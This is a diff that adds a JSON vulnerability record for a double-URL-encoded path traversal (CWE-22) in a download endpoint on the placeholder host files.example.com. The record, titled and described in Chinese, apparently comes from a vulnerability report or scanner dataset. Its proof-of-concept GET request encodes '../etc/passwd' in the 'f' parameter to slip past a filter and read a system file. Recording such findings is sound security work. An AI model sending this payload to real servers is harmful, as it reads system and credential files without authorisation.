@@ -1,0 +1,19 @@
+{
+  "vuln_id": "VULN-2026-0019",
+  "vuln_type": "path_traversal",
+  "cwe": "CWE-22",
+  "title": "下载接口双重编码路径穿越",
+  "severity": "high",
+  "target": {"scheme": "https", "host": "files.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://files.example.com/dl?f=%252e%252e%252fetc%2Fpasswd",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Referer": "https://files.example.com/"
+    },
+    "query": {"f": "%2e%2e%2fetc/passwd"},
+    "client_ip": "203.0.113.33"
+  },
+  "description": "f 参数双重 URL 编码绕过过滤读取任意文件"
+}
